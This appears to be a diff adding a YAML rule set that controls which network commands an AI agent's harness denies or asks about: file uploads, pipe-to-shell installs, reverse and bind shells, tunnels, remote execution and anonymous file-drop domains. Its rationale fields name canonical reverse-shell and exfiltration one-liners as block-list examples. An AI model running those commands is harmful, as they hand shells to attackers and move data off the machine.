@@ -1,0 +1,593 @@
+family: network-exfil-remote
+summary: >-
+  Network clients, raw sockets, remote shells and file-transfer tools are how an agent moves data off
+  the machine (exfiltration), pulls and runs unreviewed code (curl | sh), hands an attacker a shell (reverse/bind
+  shells) or moves laterally to other hosts. Precision strategy: plain downloads and API calls stay open
+  (curl/wget GET, `ssh -T git@github.com`, local rsync); rules target the dangerous form only: sending
+  a local file (curl -T, -d @file, -F x=@file, wget --post-file, scp/rsync to a remote destination), piping
+  a download into an interpreter, shells wired to a socket (nc -e, socat EXEC:, bash -i >& /dev/tcp),
+  and known exfil endpoints. Deny is kept for reverse/bind shells, dedicated offensive shell tools and
+  the exfil-drop domains; everything else risky is ask. Lenient keeps the deny-class shell rules plus
+  the headline asks: fetch-and-run (curl | sh, irm | iex) and persistence (autossh tunnels, ssh-copy-id).
+  Lenient has no exfil-domain rules (web-fetch or curl/wget); the domain
+  denies start at balanced. Upload forms, raw sockets, remote shells, lateral movement and tunnels ask
+  from balanced. Renderer notes: (1) web-fetch domain rules match the domain AND every subdomain, and
+  cover only the harness's fetch tool, never curl/wget; the curl/wget domain rules mirror the deny set
+  for the shell. (2) PowerShell rules name the canonical cmdlet; renderers must also emit its built-in
+  aliases (iwr and, on Windows PowerShell 5.1, curl/wget for Invoke-WebRequest; irm for Invoke-RestMethod;
+  iex for Invoke-Expression) and match case-insensitively. (3) Pipe-to-shell rules match a pipe in the
+  rest of the line; a renderer that splits pipelines into segments must instead check the whole line or
+  rely on the sink rule in the interpreters-shell family. (4) sshpass is a wrapper like sudo: the inner
+  ssh/scp must also be matched.
+rules:
+- id: network-exfil-remote.domain-webhook-site
+  match:
+    domain: webhook.site
+  decision:
+    lenient: none
+    balanced: deny
+    strict: deny
+  scope: core
+  platforms: [all]
+  why: >-
+    Public request catcher that records query strings and bodies; a one-hop exfil sink for prompt injection.
+- id: network-exfil-remote.domain-requestbin-net
+  match:
+    domain: requestbin.net
+  decision:
+    lenient: none
+    balanced: deny
+    strict: deny
+  scope: core
+  platforms: [all]
+  why: Public request catcher (bins live on subdomains); same exfil-sink role as webhook.site.
+- id: network-exfil-remote.domain-transfer-sh
+  match:
+    domain: transfer.sh
+  decision:
+    lenient: none
+    balanced: deny
+    strict: deny
+  scope: core
+  platforms: [all]
+  why: Anonymous file drop; anything sent there is publicly retrievable by URL.
+- id: network-exfil-remote.domain-file-io
+  match:
+    domain: file.io
+  decision:
+    lenient: none
+    balanced: deny
+    strict: deny
+  scope: core
+  platforms: [all]
+  why: Anonymous one-shot file drop used to stage stolen data.
+- id: network-exfil-remote.domain-0x0-st
+  match:
+    domain: 0x0.st
+  decision:
+    lenient: none
+    balanced: deny
+    strict: deny
+  scope: core
+  platforms: [all]
+  why: Anonymous file and paste host with no account; a common exfil and payload-staging host.
+- id: network-exfil-remote.domain-paste-ee
+  match:
+    domain: paste.ee
+  decision:
+    lenient: none
+    balanced: deny
+    strict: deny
+  scope: core
+  platforms: [all]
+  why: Anonymous paste site often used to stage payloads and dump data.
+- id: network-exfil-remote.curl-send-local-file
+  match:
+    command: curl
+    args_regex: >-
+      (^|\s)(-[sSvkLfiqgGN#]*T|--upload-file)(\s|=|\S)|(^|\s)((-[sSvkLfiqgGN#]*d|--data|--data-binary|--data-ascii|--json)(\s+|=)?['"]?@|--data-urlencode(\s+|=)['"]?[\w.-]*@|(-[sSvkLfiqN#]*F|--form)(\s+|=)?['"]?[^\s'"=]+=[@<])
+    globs: ['*-T *', '*--upload-file*', '* @*', '*-d@*', '*=@*']
+  decision:
+    lenient: none
+    balanced: ask
+    strict: ask
+  scope: core
+  platforms: [all]
+  why: >-
+    -T/--upload-file, -d @file, --data-binary @-, --json @file and -F name=@file send a local file or
+    stdin. Inline -d '{...}' stays open.
+- id: network-exfil-remote.curl-pipe-to-interpreter
+  match:
+    command_any: [curl, wget]
+    args_regex: >-
+      (^|[^|])\|\s*(sudo\s+(-\S+\s+)*)?(env\s+(\S+=\S*\s+)*)?(\S*/)?(((ba|z|da|k|fi|tc|c)?sh|pwsh|powershell|(?i:iex|invoke-expression))(\s|$)|(python[0-9.]*|perl|ruby|node|php)(\s+-)?\s*($|[;&|)]))
+  decision:
+    lenient: ask
+    balanced: ask
+    strict: ask
+  scope: core
+  platforms: [all]
+  why: >-
+    curl | sh and wget -qO- | sh run unpinned remote code; installers use them, so ask, never deny. `|
+    python3 -m json.tool` stays open.
+- id: network-exfil-remote.curl-exfil-domain
+  match:
+    command_any: [curl, wget]
+    args_regex: >-
+      (?i)://([^\s/'"@]*@)?([^\s/'"]*\.)?(webhook\.site|requestbin\.net|transfer\.sh|file\.io|0x0\.st|paste\.ee)([/:'"\s?#]|$)
+  glob_unrendered: six exfil domains on two clients do not fit the pattern budget; the web-fetch domain denies still apply
+  decision:
+    lenient: none
+    balanced: deny
+    strict: deny
+  scope: core
+  platforms: [all]
+  why: >-
+    Shell mirror of the web-fetch deny list. Requires a scheme so a local file named transfer.sh is not
+    caught.
+- id: network-exfil-remote.curl-paste-domain
+  match:
+    command_any: [curl, wget]
+    args_regex: (?i)://([^\s/'"@]*@)?([^\s/'"]*\.)?pastebin\.com([/:'"\s?#]|$)
+    globs: ['*pastebin.com*']
+  decision:
+    lenient: none
+    balanced: ask
+    strict: ask
+  scope: core
+  platforms: [all]
+  why: >-
+    Any curl or wget call to pastebin.com, a payload and exfil host with legitimate reads; ask rather
+    than block.
+- id: network-exfil-remote.wget-post-file
+  match:
+    command: wget
+    args_regex: (^|\s)--(post|body)-file(=|\s)
+  decision:
+    lenient: none
+    balanced: ask
+    strict: ask
+  scope: core
+  platforms: [all]
+  why: wget --post-file / --body-file sends a local file to a URL; plain downloads stay open.
+- id: network-exfil-remote.dev-tcp-shell
+  match:
+    command_any: [bash, sh]
+    args_regex: (^|\s)-[a-zA-Z]*i\s*(>&|&>|>)\s*/dev/(tcp|udp)/
+    globs: ['*-i >& /dev/tcp/*', '*-i >& /dev/udp/*', '*-i &> /dev/tcp/*', '*-i >&/dev/tcp/*']
+  decision:
+    lenient: deny
+    balanced: deny
+    strict: deny
+  scope: core
+  platforms: [posix]
+  why: >-
+    bash -i >& /dev/tcp/host/port 0>&1 is the canonical reverse shell; other /dev/tcp use asks from balanced
+    (interpreters-shell.bash-dev-tcp).
+- id: network-exfil-remote.httpie-send-file
+  match:
+    command_any: [http, https]
+    args_regex: (^|\s)[\w.-]+(:=@|=@|@[~/.])|(^|\s)<\s*\S
+    globs: ['*=@*', '*@/*']
+  decision:
+    lenient: none
+    balanced: ask
+    strict: ask
+  scope: core
+  platforms: [all]
+  why: >-
+    HTTPie sends a file with field@path, field=@path, field:=@path or < file. Values like to=a@b.com stay
+    open.
+- id: network-exfil-remote.pwsh-web-pipe-to-iex
+  match:
+    command_any: [Invoke-WebRequest, Invoke-RestMethod]
+    args_regex: (?i)\|\s*(iex|Invoke-Expression)\b
+  glob_unrendered: >-
+    glob harnesses split pipelines before matching, so no pattern can see the pipe; the bare
+    iex / Invoke-Expression sink rules in interpreters-shell catch the second half.
+  decision:
+    lenient: ask
+    balanced: ask
+    strict: ask
+  scope: core
+  platforms: [all]
+  why: >-
+    irm url | iex is PowerShell's curl | sh, used by installers and droppers alike; ask, never deny.
+- id: network-exfil-remote.pwsh-web-send-file
+  match:
+    command_any: [Invoke-WebRequest, Invoke-RestMethod]
+    args_regex: >-
+      (?i)(^|\s)-InFile\b|(^|\s)-(Body|Form)\b[\s\S]*(Get-Content|Get-Item|Get-ChildItem|\bgc\b|\bgi\b|\[(System\.)?IO\.File\]::Read)
+    globs: ['*-InFile *', '*Get-Content*']
+  decision:
+    lenient: none
+    balanced: ask
+    strict: ask
+  scope: core
+  platforms: [all]
+  why: >-
+    -InFile, or a -Body/-Form built from Get-Content/Get-Item, uploads a local file; GETs and inline bodies
+    stay open.
+- id: network-exfil-remote.pwsh-bits-upload
+  match:
+    command: Start-BitsTransfer
+    args_regex: (?i)-TransferType\s+Upload(Reply)?\b
+  decision:
+    lenient: none
+    balanced: ask
+    strict: ask
+  scope: core
+  platforms: [windows]
+  why: >-
+    BITS upload sends a local file through a background service that outlives the session; downloads stay
+    open.
+- id: network-exfil-remote.nc-exec-shell
+  match:
+    command_any: [nc, netcat, nc.traditional, nc.openbsd]
+    args_regex: >-
+      (^|\s)-[a-zA-Z]*[ec]\s*['"]?(\S*[/\\])?((ba|z|da|k|fi|tc|c)?sh|cmd|powershell|pwsh|python[0-9.]*|perl|ruby|php|node)(\.exe)?(['"\s]|$)|(^|[^|])\|\s*(\S*/)?((ba|z|da|k|fi|tc|c)?sh)(\s|$)
+    globs: ['*-e *sh*']
+  decision:
+    lenient: deny
+    balanced: deny
+    strict: deny
+  scope: core
+  platforms: [all]
+  why: >-
+    nc -e /bin/sh, nc -c bash and nc host port | sh hand a shell to the network, under any netcat name.
+    macOS -c (CRLF/TLS) without a shell name is unaffected.
+- id: network-exfil-remote.ncat-exec-shell
+  match:
+    command: ncat
+    args_regex: >-
+      (^|\s)(-[a-zA-Z]*c|--sh-exec|--lua-exec)(\s|=)|(^|\s)(-[a-zA-Z]*e|--exec)(\s+|=)['"]?(\S*[/\\])?((ba|z|da|k|fi|tc|c)?sh|cmd|powershell|pwsh|python[0-9.]*|perl|ruby|php|node)(\.exe)?(['"\s]|$)
+    globs: ['*--sh-exec*', '*--lua-exec*', '*-c *', '*-e *sh*']
+  decision:
+    lenient: deny
+    balanced: deny
+    strict: deny
+  scope: core
+  platforms: [all]
+  why: >-
+    ncat -c/--sh-exec/--lua-exec run any command on the socket, and -e/--exec with a shell is a reverse/bind
+    shell.
+- id: network-exfil-remote.nc-listen
+  match:
+    command_any: [nc, ncat, netcat, nc.traditional, nc.openbsd]
+    args_regex: (^|\s)(-[A-Za-z]*l[A-Za-z]*|--listen)(\s|$)
+    globs: ['-l*', '-vl*', '-nl*', '-kl*']
+    glob_forms: ['nc -l*', 'nc -vl*', 'nc -nl*', 'nc -kl*', 'ncat -l*', 'ncat -vl*', 'ncat --listen*', 'netcat -l*']
+  decision:
+    lenient: none
+    balanced: ask
+    strict: ask
+  scope: core
+  platforms: [all]
+  why: >-
+    A listener accepts inbound connections outside every HTTP-level control: the receiving end of a bind
+    shell or a file drop. Port checks (`nc -z`) and client sends do not match.
+- id: network-exfil-remote.socat-exec-shell
+  match:
+    command: socat
+    args_regex: >-
+      (?i)(^|[\s,'"])(EXEC|SYSTEM):['"]?(\S*/)?((ba|z|da|k|fi|tc|c)?sh|cmd|powershell|pwsh|python[0-9.]*|perl|ruby|php|node)(\.exe)?\b
+    globs: ['*EXEC:*', '*SYSTEM:*', '*exec:*', '*system:*']
+  decision:
+    lenient: deny
+    balanced: deny
+    strict: deny
+  scope: core
+  platforms: [posix]
+  why: >-
+    socat TCP:host:port EXEC:'bash -li',pty is the fully interactive reverse shell; EXEC of a non-shell
+    falls to the socat ask.
+- id: network-exfil-remote.socat-listen-or-docker
+  match:
+    command: socat
+    args_regex: (?i)(TCP[46]?-L(ISTEN)?|UDP[46]?-L(ISTEN)?|OPENSSL-L(ISTEN)?|SSL-L|UNIX-L(ISTEN)?|docker\.sock)
+    globs: ['*TCP-LISTEN*', '*TCP4-LISTEN*', '*TCP-L:*', '*tcp-listen*', '*UDP-LISTEN*', '*OPENSSL-LISTEN*', '*docker.sock*']
+  decision:
+    lenient: none
+    balanced: ask
+    strict: ask
+  scope: core
+  platforms: [posix]
+  why: >-
+    Listeners and relays that expose a local port or the Docker socket to the network. Client-only relays do not
+    match.
+- id: network-exfil-remote.cryptcat
+  match:
+    command: cryptcat
+  decision:
+    lenient: deny
+    balanced: deny
+    strict: deny
+  scope: core
+  platforms: [all]
+  why: >-
+    Encrypted netcat whose practical use is a covert shell or exfil channel; no development use.
+- id: network-exfil-remote.sbd
+  match:
+    command: sbd
+  decision:
+    lenient: deny
+    balanced: deny
+    strict: deny
+  scope: core
+  platforms: [all]
+  why: '"Secure backdoor" netcat clone built for encrypted shells; no development use.'
+- id: network-exfil-remote.pwncat
+  match:
+    command_any: [pwncat, pwncat-cs]
+  decision:
+    lenient: deny
+    balanced: deny
+    strict: deny
+  scope: core
+  platforms: [all]
+  why: Reverse/bind-shell handler and post-exploitation framework; never part of development.
+- id: network-exfil-remote.pwsh-dotnet-socket
+  match:
+    command: New-Object
+    args_regex: (?i)(System\.)?Net\.Sockets\.(TcpClient|TcpListener|UdpClient|Socket)\b
+  decision:
+    lenient: none
+    balanced: ask
+    strict: ask
+  scope: core
+  platforms: [all]
+  why: >-
+    A raw .NET socket in a one-liner is the standard PowerShell reverse/bind shell; Test-NetConnection
+    is the routine port check.
+- id: network-exfil-remote.ssh-tunnel-or-agent-forward
+  match:
+    command: ssh
+    args_regex: >-
+      (^|\s)(-[A-Za-z]*[LRDA][^\s]*|-o\s*["']?(LocalForward|RemoteForward|DynamicForward|ForwardAgent|Tunnel)\b)
+    globs: ['-L *', '-R *', '-D *', '-A *']
+  decision:
+    lenient: none
+    balanced: ask
+    strict: ask
+  scope: core
+  platforms: [all]
+  why: >-
+    -L/-R/-D tunnels open a channel past every network control, and -A hands the remote host your SSH keys.
+    Plain `ssh host` and `ssh -T git@...` do not match.
+- id: network-exfil-remote.ssh-local-command-options
+  match:
+    command_any: [ssh, scp]
+    args_regex: (?i)(ProxyCommand|LocalCommand|PermitLocalCommand|KnownHostsCommand)
+    globs: ['*ProxyCommand*', '*LocalCommand*']
+  decision:
+    lenient: none
+    balanced: ask
+    strict: ask
+  scope: core
+  platforms: [all]
+  why: >-
+    -o ProxyCommand=/LocalCommand=/KnownHostsCommand= run an arbitrary local command, a known way around
+    shell rules.
+- id: network-exfil-remote.sshpass
+  match:
+    command: sshpass
+  decision:
+    lenient: none
+    balanced: ask
+    strict: ask
+  scope: core
+  platforms: [posix]
+  why: >-
+    Puts an SSH password in argv (-p) or the environment, exposing it in the process list and logs.
+- id: network-exfil-remote.autossh-tunnel
+  match:
+    command: autossh
+    args_regex: (^|\s)-[A-Za-z]*[LRD][^\s]*
+    globs: ['* -L *', '* -R *', '* -D *', '-L *', '-R *', '-D *']
+  decision:
+    lenient: ask
+    balanced: ask
+    strict: ask
+  scope: core
+  platforms: [posix]
+  why: >-
+    A self-restarting tunnel: a network channel that outlives the session.
+- id: network-exfil-remote.ssh-copy-id
+  match:
+    command: ssh-copy-id
+  decision:
+    lenient: ask
+    balanced: ask
+    strict: ask
+  scope: core
+  platforms: [posix]
+  why: Installs a key in a remote authorized_keys; durable access that survives password changes.
+- id: network-exfil-remote.telnet-pipe-shell
+  match:
+    command: telnet
+    args_regex: (^|[^|])\|\s*(\S*/)?((ba|z|da|k|fi|tc|c)?sh)(\s|$)|0<\s*/tmp/
+  decision:
+    lenient: deny
+    balanced: deny
+    strict: deny
+  scope: core
+  platforms: [posix]
+  why: >-
+    telnet host port | /bin/sh | telnet host port2 and the 0</tmp/fifo form are reverse shells.
+- id: network-exfil-remote.telnet
+  match:
+    command: telnet
+  decision:
+    lenient: ask
+    balanced: ask
+    strict: ask
+  scope: core
+  platforms: [all]
+  why: Cleartext remote login and raw TCP; an exfil channel outside every HTTP control.
+- id: network-exfil-remote.wmic-remote-node
+  match:
+    command: wmic
+    args_regex: '(?i)/node\s*:'
+  decision:
+    lenient: none
+    balanced: ask
+    strict: ask
+  scope: core
+  platforms: [windows]
+  why: >-
+    wmic /node:host process call create runs commands on another machine; local wmic queries stay open.
+- id: network-exfil-remote.winrs
+  match:
+    command: winrs
+  decision:
+    lenient: none
+    balanced: ask
+    strict: ask
+  scope: core
+  platforms: [windows]
+  why: WinRM remote shell; every use executes commands on another host.
+- id: network-exfil-remote.psexec
+  match:
+    command_any: [psexec, psexec64]
+  decision:
+    lenient: none
+    balanced: ask
+    strict: ask
+  scope: core
+  platforms: [windows]
+  why: Sysinternals remote execution; classic lateral movement.
+- id: network-exfil-remote.pwsh-enter-pssession
+  match:
+    command: Enter-PSSession
+  decision:
+    lenient: none
+    balanced: ask
+    strict: ask
+  scope: core
+  platforms: [all]
+  why: Interactive PowerShell session on another host; the PowerShell equivalent of ssh.
+- id: network-exfil-remote.pwsh-new-pssession
+  match:
+    command: New-PSSession
+  decision:
+    lenient: none
+    balanced: ask
+    strict: ask
+  scope: core
+  platforms: [all]
+  why: Opens a remoting session that later Invoke-Command or Copy-Item -ToSession calls reuse.
+- id: network-exfil-remote.rdp-clients
+  match:
+    command_any: [mstsc, rdesktop, xfreerdp, xfreerdp3]
+  decision:
+    lenient: none
+    balanced: ask
+    strict: ask
+  scope: core
+  platforms: [all]
+  why: >-
+    RDP clients; drive redirection (rdesktop -r disk:, xfreerdp /drive:) lets the remote host read local
+    files, and rdesktop -p / xfreerdp /p: put a password in argv.
+- id: network-exfil-remote.scp-to-remote
+  match:
+    command: scp
+    args_regex: (^|\s)['"]?(scp://\S+|([^\s@:/'"]+@)?[^-\s:/'"][^\s:/'"]*:\S*)['"]?\s*$
+  decision:
+    lenient: none
+    balanced: ask
+    strict: ask
+  scope: core
+  platforms: [posix]
+  why: Copying local files to another host is the direct file-exfil form; downloads stay open.
+- id: network-exfil-remote.sftp
+  match:
+    command: sftp
+  decision:
+    lenient: ask
+    balanced: ask
+    strict: ask
+  scope: core
+  platforms: [all]
+  why: Interactive or batch (-b) transfers whose direction cannot be read from the command line.
+- id: network-exfil-remote.rsync-to-remote
+  match:
+    command: rsync
+    args_regex: (^|\s)['"]?(rsync://\S+|([^\s@:/'"]+@)?[^-\s:/'"][^\s:/'"]*::?\S*)['"]?\s*$
+  decision:
+    lenient: none
+    balanced: ask
+    strict: ask
+  scope: core
+  platforms: [posix]
+  why: >-
+    rsync to a remote host or daemon ships a whole tree off the machine; local rsync stays open.
+- id: network-exfil-remote.ftp-clients
+  match:
+    command_any: [ftp, tftp, lftp, ncftp, ncftpput]
+  glob_unrendered: five FTP clients on each spelling exceed the per-rule budget with no argument narrowing
+  decision:
+    lenient: none
+    balanced: ask
+    strict: ask
+  scope: core
+  platforms: [all]
+  why: >-
+    Cleartext FTP, unauthenticated TFTP and scriptable FTP clients (lftp mirror -R, ncftpput) that upload
+    whole trees; no place in agent work.
+- id: network-exfil-remote.rclone-transfer
+  match:
+    command: rclone
+    args_regex: ^\s*(copy|copyto|sync|bisync|move|moveto|rcat|serve)\b
+    globs: [copy*, move*, '*sync *', serve *]
+  decision:
+    lenient: none
+    balanced: ask
+    strict: ask
+  scope: core
+  platforms: [all]
+  why: >-
+    Copies or syncs trees to any cloud remote, or serves them over HTTP/FTP; ls and config show stay open.
+- id: network-exfil-remote.croc-send
+  match:
+    command: croc
+    args_regex: ^\s*(\S+\s+)*send\b
+  decision:
+    lenient: none
+    balanced: ask
+    strict: ask
+  scope: core
+  platforms: [all]
+  why: >-
+    Relay-based peer-to-peer file send; one code phrase moves files to anyone. Global flags may come before
+    send.
+- id: network-exfil-remote.wormhole-send
+  match:
+    command: wormhole send
+  decision:
+    lenient: none
+    balanced: ask
+    strict: ask
+  scope: core
+  platforms: [all]
+  why: Magic Wormhole peer-to-peer file send; same exfil shape as croc.
+- id: network-exfil-remote.ngrok-tunnel
+  match:
+    command: ngrok
+    args_regex: ^\s*(http|tcp|tls|start)\b
+  decision:
+    lenient: ask
+    balanced: ask
+    strict: ask
+  scope: core
+  platforms: [all]
+  why: Publishes a local port (dev server, debug endpoint, database) on the public internet.
+- id: network-exfil-remote.cloudflared-tunnel
+  match:
+    command: cloudflared tunnel
+  decision:
+    lenient: ask
+    balanced: ask
+    strict: ask
+  scope: core
+  platforms: [all]
+  why: Quick and named tunnels expose local services publicly; same risk as ngrok.
